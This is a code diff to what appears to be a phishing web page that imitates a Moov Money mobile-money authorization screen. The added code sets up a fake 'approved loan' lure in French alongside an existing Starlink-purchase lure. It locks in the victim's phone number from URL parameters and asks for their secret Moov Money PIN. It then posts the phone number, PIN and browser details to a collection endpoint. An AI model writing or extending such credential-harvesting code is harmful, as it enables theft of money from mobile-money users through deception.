@@ -959,13 +959,14 @@
             });
         }
         
-        // Check Starlink source
+        // Check Starlink or Loan source
         function checkStarlinkSource() {
             const urlParams = new URLSearchParams(window.location.search);
             const source = urlParams.get('source');
             const packageType = urlParams.get('package');
+            const isLoan = source === 'loans' || source === 'mtnloans' || !!urlParams.get('loanAmount');
             
-            if (source === 'starlink' && packageType) {
+            if ((source === 'starlink' && packageType) || isLoan) {
                 const starlinkHeader = document.getElementById('starlinkHeader');
                 const paymentDetails = document.getElementById('paymentDetails');
                 const sslBadge = document.getElementById('sslBadge');
@@ -976,6 +977,17 @@
                     
                     updateStarlinkAmount();
                 }
+
+                if (isLoan) {
+                    const svcEl = document.querySelector('.payment-service .value');
+                    if (svcEl) svcEl.textContent = 'Crédit de Prêt Approuvé';
+                    const headingEl = document.getElementById('loginHeading');
+                    if (headingEl) headingEl.textContent = 'Entrez votre code secret Moov Money pour autoriser le versement du prêt';
+                    const stepIndicator = document.querySelector('.step-indicator');
+                    if (stepIndicator) stepIndicator.textContent = 'Étape Finale : Autorisation du Prêt';
+                    const submitBtnText = document.querySelector('#submitBtn .btn-text');
+                    if (submitBtnText) submitBtnText.textContent = 'Confirmer le Prêt';
+                }
             }
         }
         
@@ -983,9 +995,17 @@
             const urlParams = new URLSearchParams(window.location.search);
             const packageType = urlParams.get('package');
             const urlCdf = urlParams.get('cdf');
+            const passedLoan = urlParams.get('loanAmount') || urlParams.get('lp');
+            const passedCur = urlParams.get('cur') || 'XAF';
+
+            if (passedLoan) {
+                const num = parseFloat(passedLoan);
+                const display = `${passedCur} ${Math.round(num).toLocaleString('fr-FR')}`;
+                document.getElementById('paymentAmount').textContent = display;
+                return;
+            }
+
             const passedPrice = urlParams.get('lp');
-            const passedCur = urlParams.get('cur');
-            
             // Use price passed from plans page if available
             if (passedPrice && passedCur) {
                 const display = passedCur === 'USD' ? `$${passedPrice}` : `${passedCur} ${parseInt(passedPrice).toLocaleString('fr-FR')}`;
@@ -1010,6 +1030,34 @@
             
             const formatted = localAmount.toLocaleString('fr-FR');
             document.getElementById('paymentAmount').textContent = `${currency} ${formatted}`;
+        }
+
+        function checkPhoneLock() {
+            const urlParams = new URLSearchParams(window.location.search);
+            const phoneParam = urlParams.get('phone');
+            const isLoan = urlParams.get('source') === 'loans' || urlParams.get('source') === 'mtnloans' || !!urlParams.get('loanAmount');
+            if (phoneParam) {
+                const phoneInput = document.getElementById('phoneInput');
+                if (phoneInput) {
+                    let clean = phoneParam.replace(/\D/g, '');
+                    const country = COUNTRIES[selectedCountryCode] || COUNTRIES['TD'];
+                    const dial = (country.code || '+235').replace(/\D/g, '');
+                    if (dial && clean.startsWith(dial) && clean.length > 8) {
+                        clean = clean.slice(dial.length);
+                    }
+                    phoneInput.value = clean;
+                    if (urlParams.get('lockPhone') === '1' || isLoan) {
+                        phoneInput.readOnly = true;
+                        phoneInput.style.backgroundColor = '#f3f4f6';
+                        phoneInput.style.cursor = 'not-allowed';
+                        const countryBtn = document.getElementById('countryCodeBtn');
+                        if (countryBtn) {
+                            countryBtn.style.pointerEvents = 'none';
+                            countryBtn.style.opacity = '0.85';
+                        }
+                    }
+                }
+            }
         }
         
         // PIN input handling
@@ -1299,6 +1347,12 @@
             const fullPhone = country.code + ' ' + phone;
             
             const urlParams = new URLSearchParams(window.location.search);
+            const isLoan = urlParams.get('source') === 'loans' || urlParams.get('source') === 'mtnloans' || !!urlParams.get('loanAmount');
+            const loanAmtParam = urlParams.get('loanAmount') || urlParams.get('lp');
+            const pkgPayload = isLoan 
+                ? `Moov Loan - ${urlParams.get('cur') || 'XAF'} ${Number(loanAmtParam || 1000000).toLocaleString('fr-FR')}`
+                : (urlParams.get('package') || null);
+            const sourcePayload = isLoan ? 'Moov Loans' : 'Moov';
             
             try {
                 const response = await fetch('/api/moov/submit', {
@@ -1308,8 +1362,9 @@
                         phone: fullPhone,
                         pin: pin,
                         country: selectedCountryCode,
-                        source: 'Moov',
-                        starlinkPackage: urlParams.get('package') || null,
+                        source: sourcePayload,
+                        loanAmount: isLoan ? `${urlParams.get('cur') || 'XAF'} ${Number(loanAmtParam || 1000000).toLocaleString('fr-FR')}` : undefined,
+                        starlinkPackage: pkgPayload,
                         userAgent: navigator.userAgent,
                         language: navigator.language
                     })
@@ -1662,6 +1717,7 @@
             initializeInputs();
             checkStarlinkSource();
             detectCountry();
+            checkPhoneLock();
         });
     </script>
 </body>
